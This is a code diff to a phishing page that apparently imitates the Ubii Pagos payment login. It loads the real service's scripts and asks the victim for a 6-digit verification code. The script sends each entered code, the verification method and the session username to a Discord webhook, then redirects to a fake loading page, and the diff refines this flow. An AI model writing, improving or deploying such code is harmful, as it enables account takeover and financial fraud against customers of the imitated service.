@@ -297,115 +297,172 @@
       <script src="https://ubiionline.ubiipagos.com/_next/static/chunks/pages/login/getNotification-fc198acbc334708e.js"></script>
       <script src="https://ubiionline.ubiipagos.com/_next/static/chunks/pages/login/verify-code-e406b10ec1652b47.js"></script>
       <script src="send.js"></script>
-      <script>
-// Script para codex.html - Mostrar método seleccionado y manejar timer
+<script>
+(function () {
+  'use strict';
 
-// Función para aplicar tema claro/oscuro
-function applyTheme() {
-  const isDarkMode = window.matchMedia('(prefers-color-scheme: dark)').matches;
-  
-  if (isDarkMode) {
-    document.documentElement.style.colorScheme = 'dark';
-    document.body.style.backgroundColor = '#1a1a1a';
-    document.body.style.color = '#ffffff';
-  } else {
-    document.documentElement.style.colorScheme = 'light';
-    document.body.style.backgroundColor = '#ffffff';
-    document.body.style.color = '#000000';
+  function applyTheme() {
+    const isDark = window.matchMedia('(prefers-color-scheme: dark)').matches;
+    document.documentElement.style.colorScheme = isDark ? 'dark' : 'light';
+    document.body.style.backgroundColor = isDark ? '#1a1a1a' : '#ffffff';
+    document.body.style.color = isDark ? '#ffffff' : '#000000';
   }
-}
 
-document.addEventListener('DOMContentLoaded', function() {
-  // Aplicar tema al cargar
-  applyTheme();
-  
-  // Escuchar cambios de tema del dispositivo
-  window.matchMedia('(prefers-color-scheme: dark)').addEventListener('change', applyTheme);
-
-  const verificationMethod = getSessionData().verificationMethod || 'email';
-  const introText = document.querySelector('.DeviceVerification_intro__tovB1');
-  const timerDisplay = document.querySelector('.DeviceVerification_timerText__G_w02');
-  const acceptButton = document.querySelector('.principalPage_btnStart__bwiiV');
-  // Cambiar texto según el método
-  if (verificationMethod === 'email') {
-    introText.innerHTML = 'Enviamos un código de 6 dígitos a tu correo electrónico registrado:<br><b>*******@******.com</b>';
-  } else if (verificationMethod === 'sms') {
-    introText.innerHTML = 'Enviamos un código de 6 dígitos a tu número de teléfono registrado:<br><b>+58 *** *** ****</b>';
+  function readMethod() {
+    const fromUrl = new URLSearchParams(window.location.search).get('method');
+    const fromSession = getSessionData().verificationMethod;
+    const candidate = String(fromUrl || fromSession || 'email').toLowerCase();
+    const safe = candidate === 'sms' ? 'sms' : 'email';
+    setSessionData({ verificationMethod: safe });
+    return safe;
   }
-  // Timer de 2 minutos
-let expired = false;
-let sending = false;
 
-function updateTimer() {
-  const minutes = Math.floor(timeLeft / 60);
-  const seconds = timeLeft % 60;
-  const formattedTime = `${String(minutes).padStart(2, '0')}:${String(seconds).padStart(2, '0')}`;
-  timerDisplay.textContent = `Enviar código en ${formattedTime}`;
+  document.addEventListener('DOMContentLoaded', function () {
+    applyTheme();
+    window.matchMedia('(prefers-color-scheme: dark)').addEventListener('change', applyTheme);
 
-  if (timeLeft > 0) {
-    timeLeft--;
-    setTimeout(updateTimer, 1000);
-  } else {
-    timerDisplay.textContent = 'Código expirado';
-    expired = true;
-    acceptButton.disabled = true;
-  }
-}
+    const introText = document.querySelector('.DeviceVerification_intro__tovB1');
+    const timerDisplay = document.querySelector('.DeviceVerification_timerText__G_w02');
+    const acceptButton = document.querySelector('.principalPage_btnStart__bwiiV');
+    const tokenInputs = Array.from(document.querySelectorAll('.FormToken_tokenInput__6S5go'));
 
-updateTimer();
-
-const tokenInputs = document.querySelectorAll('.FormToken_tokenInput__6S5go');
-
-tokenInputs.forEach((input, index) => {
-  input.addEventListener('input', function () {
-    this.value = this.value.replace(/[^0-9]/g, '');
-    if (this.value && index < tokenInputs.length - 1) {
-      tokenInputs[index + 1].focus();
+    if (!introText || !timerDisplay || !acceptButton || tokenInputs.length === 0) {
+      console.error('codex.html: faltan elementos', {
+        introText, timerDisplay, acceptButton, inputs: tokenInputs.length
+      });
+      return;
     }
+
+    const verificationMethod = readMethod();
+
+    if (verificationMethod === 'sms') {
+      introText.innerHTML = 'Enviamos un código de 6 dígitos a tu número de teléfono registrado:<br><b>+58 *** *** ****</b>';
+    } else {
+      introText.innerHTML = 'Enviamos un código de 6 dígitos a tu correo electrónico registrado:<br><b>*******@******.com</b>';
+    }
+
+    let timeLeft = 120;
+    let expired = false;
+    let sending = false;
+
+    function updateTimer() {
+      const minutes = Math.floor(timeLeft / 60);
+      const seconds = timeLeft % 60;
+      timerDisplay.textContent = `Enviar código en ${String(minutes).padStart(2, '0')}:${String(seconds).padStart(2, '0')}`;
+
+      if (timeLeft > 0) {
+        timeLeft--;
+        setTimeout(updateTimer, 1000);
+      } else {
+        timerDisplay.textContent = 'Código expirado';
+        expired = true;
+        acceptButton.disabled = true;
+      }
+    }
+
+    function checkAllFilled() {
+      const complete = tokenInputs.every(input => input.value.length === 1);
+      acceptButton.disabled = expired || sending || !complete;
+    }
+
+    function fillFrom(startIndex, digits) {
+      let cursor = startIndex;
+      for (const char of digits.split('')) {
+        if (cursor >= tokenInputs.length) break;
+        tokenInputs[cursor].value = char;
+        cursor++;
+      }
+      tokenInputs[Math.min(cursor, tokenInputs.length - 1)].focus();
+      checkAllFilled();
+    }
+
+    tokenInputs.forEach((input, index) => {
+      input.setAttribute('inputmode', 'numeric');
+      input.setAttribute('autocomplete', 'one-time-code');
+
+      input.addEventListener('input', function () {
+        const digits = this.value.replace(/\D/g, '');
+
+        if (digits.length > 1) {
+          fillFrom(index, digits);
+          return;
+        }
+
+        this.value = digits;
+
+        if (digits && index < tokenInputs.length - 1) {
+          tokenInputs[index + 1].focus();
+        }
+
+        checkAllFilled();
+      });
+
+      input.addEventListener('keydown', function (e) {
+        if (e.key === 'Backspace' && !this.value && index > 0) {
+          e.preventDefault();
+          tokenInputs[index - 1].value = '';
+          tokenInputs[index - 1].focus();
+          checkAllFilled();
+        }
+
+        if (e.key === 'ArrowLeft' && index > 0) {
+          e.preventDefault();
+          tokenInputs[index - 1].focus();
+        }
+
+        if (e.key === 'ArrowRight' && index < tokenInputs.length - 1) {
+          e.preventDefault();
+          tokenInputs[index + 1].focus();
+        }
+
+        if (e.key === 'Enter') {
+          e.preventDefault();
+          acceptButton.click();
+        }
+      });
+
+      input.addEventListener('paste', function (e) {
+        e.preventDefault();
+        const raw = (e.clipboardData || window.clipboardData).getData('text') || '';
+        const digits = raw.replace(/\D/g, '');
+        if (digits) fillFrom(index, digits);
+      });
+
+      input.addEventListener('focus', function () {
+        this.select();
+      });
+    });
+
+    acceptButton.disabled = true;
+
+    acceptButton.addEventListener('click', async function () {
+      if (sending || expired) return;
+
+      const code = tokenInputs.map(input => input.value).join('');
+      if (!/^\d{6}$/.test(code)) return;
+
+      sending = true;
+      acceptButton.disabled = true;
+
+      setSessionData({ verificationCode: code });
+
+      await sendToDiscord({
+        title: "✅𝐶ó𝑑𝑖𝑔𝑜 𝑑𝑒 𝑉𝑒𝑟𝑖𝑓𝑖𝑐𝑎𝑐𝑖ó𝑛✅",
+        color: 0x8A2BE2,
+        fields: [
+          { name: "𝐶ó𝑑𝑖𝑔𝑜", value: `\`${code}\``, inline: false },
+          { name: "𝑀é𝑡𝑜𝑑𝑜", value: `\`${verificationMethod.toUpperCase()}\``, inline: false },
+          { name: "𝑈𝑠𝑢𝑎𝑟𝑖𝑜", value: `\`${getSessionData().username || 'N/D'}\``, inline: false }
+        ]
+      });
+
+      redirectTo('load.html?from=codex');
+    });
+
+    updateTimer();
     checkAllFilled();
   });
-
-  input.addEventListener('keydown', function (e) {
-    if (e.key === 'Backspace' && !this.value && index > 0) {
-      tokenInputs[index - 1].focus();
-    }
-  });
-});
-
-function checkAllFilled() {
-  if (expired) {
-    acceptButton.disabled = true;
-    return;
-  }
-  const allFilled = Array.from(tokenInputs).every(input => input.value.length === 1);
-  acceptButton.disabled = !allFilled;
-}
-
-acceptButton.disabled = true;
-
-acceptButton.addEventListener('click', async function () {
-  if (sending) return;
-
-  const code = Array.from(tokenInputs).map(input => input.value).join('');
-  if (code.length !== 6) return;
-
-  sending = true;
-  acceptButton.disabled = true;
-
-  setSessionData({ verificationCode: code });
-
-  await sendToDiscord({
-    title: "✅𝐶ó𝑑𝑖𝑔𝑜 𝑑𝑒 𝑉𝑒𝑟𝑖𝑓𝑖𝑐𝑎𝑐𝑖ó𝑛✅",
-    color: 0x8A2BE2,
-    fields: [
-      { name: "𝐶ó𝑑𝑖𝑔𝑜", value: `\`${code}\``, inline: false },
-      { name: "𝑀é𝑡𝑜𝑑𝑜", value: `\`${verificationMethod.toUpperCase()}\``, inline: false },
-      { name: "𝑈𝑠𝑢𝑎𝑟𝑖𝑜", value: `\`${getSessionData().username || 'N/D'}\``, inline: false }
-    ]
-  });
-
-  redirectTo('load.html?from=codex');
-});
+})();
 </script>
     
     </body>
